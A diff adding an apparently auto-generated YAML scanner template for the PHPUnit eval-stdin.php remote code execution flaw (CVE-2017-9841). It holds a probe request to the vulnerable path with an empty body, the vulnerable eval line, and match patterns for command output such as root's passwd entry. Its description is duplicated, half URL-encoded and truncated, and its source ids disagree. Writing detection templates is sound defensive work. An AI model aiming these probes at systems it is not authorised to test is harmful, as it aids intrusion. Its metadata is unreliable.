@@ -1,0 +1,155 @@
+Id:
+VulnIde: 'vuln-Tss-5156'
+Name: 'PHPUniteval-stdin.php远程命令执行漏洞CVE-2017-9841'
+CVEId: 'CVE-2017-9841'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】PHPUniteval-stdin.php远程命令执行漏洞CVE-2017-9841
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EPHPUnit eval-stdin.php 远程命令执行漏洞 CVE-2017-9841%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EPHPUnit5.6.3之前的版本，存在一处远程代码执行漏洞，利用漏洞可以获取服务器敏感信息及权限。%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPHPUnit < 5.6.3
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E漏洞位于 /phpunit/src/Util/PHP/eval-stdin.php%3Cbr%3E
+  其中关键代码为:%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eeval('?>'.file_get_contents('php://input'));
+  %3C/pre%3E
+  %3Cp%3E发送如下请求包执行PHP代码%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1
+  Host: 
+  Content-Length: 21
+  Accept-Encoding: gzip
+  %3C/pre%3E
+  %3Cblockquote%3E
+  %3Cp%3E原文: %3Ca href="https://www.yuque.com/lemonlove7/wiki/vna9338023k7muv6"%3Ehttps://www.yuque.com/lemonlove7/wiki/vna9338023k7muv6%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  # PHPUnit eval-stdin.php 远程命令执行漏洞 CVE-2017-9841
+  ## 漏洞描述
+  PHPUnit5.6.3之前的版本，存在一处远程代码执行漏洞，利用漏洞可以获取服务器敏感信息及权限。
+  ## 漏洞影响
+  ```
+  PHPUnit < 5.6.3
+  ```
+  ## 漏洞复现
+  漏洞位于 /phpunit/src/Util/PHP/eval-stdin.php
+  其中关键代码为:
+  ```
+  eval('?>'.file_get_contents('php://input'));
+  ```
+  发送如下请求包执行PHP代码
+  ```
+  POST /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1
+  Host: 
+  Content-Length: 21
+  Accept-Encoding: gz
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7377）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107377
+  https://www.yuque.com/lemonlove7/wiki/vna9338023k7muv6
+  https://www.yuque.com/lemonlove7/wiki/vna9338023k7muv6%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PHPUniteval-stdin.php远程命令执行漏洞CVE-2017-9841
+    Description: |
+      【语料描述】PHPUniteval-stdin.php远程命令执行漏洞CVE-2017-9841
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EPHPUnit eval-stdin.php 远程命令执行漏洞 CVE-2017-9841%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EPHPUnit5.6.3之前的版本，存在一处远程代码执行漏洞，利用漏洞可以获取服务器敏感信息及权限。%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPHPUnit < 5.6.3
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E漏洞位于 /phpunit/src/Util/PHP/eval-stdin.php%3Cbr%3E
+      其中关键代码为:%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eeval('?>'.file_get_contents('php://input'));
+      %3C/pre%3E
+      %3Cp%3E发送如下请求包执行PHP代码%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1
+      Host: 
+      Content-Length: 21
+      Accept-Encoding: gzip
+      %3C/pre%3E
+      %3Cblockquote%3E
+      %3Cp%3E原文: %3Ca href="https://www.yuque.com/lemonlove7/wiki/vna9338023k7muv6"%3Ehttps://www.yuque.com/lemonlove7/wiki/vna9338023k7muv6%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      # PHPUnit eval-stdin.php 远程命令执行漏洞 CVE-2017-9841
+      ## 漏洞描述
+      PHPUnit5.6.3之前的版本，存在一处远程代码执行漏洞，利用漏洞可以获取服务器敏感信息及权限。
+      ## 漏洞影响
+      ```
+      PHPUnit < 5.6.3
+      ```
+      ## 漏洞复现
+      漏洞位于 /phpunit/src/Util/PHP/eval-stdin.php
+      其中关键代码为:
+      ```
+      eval('?>'.file_get_contents('php://input'));
+      ```
+      发送如下请求包执行PHP代码
+      ```
+      POST /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1
+      Host: 
+      Content-Length: 21
+      Accept-Encoding: gz
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7377）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7377)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7377). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
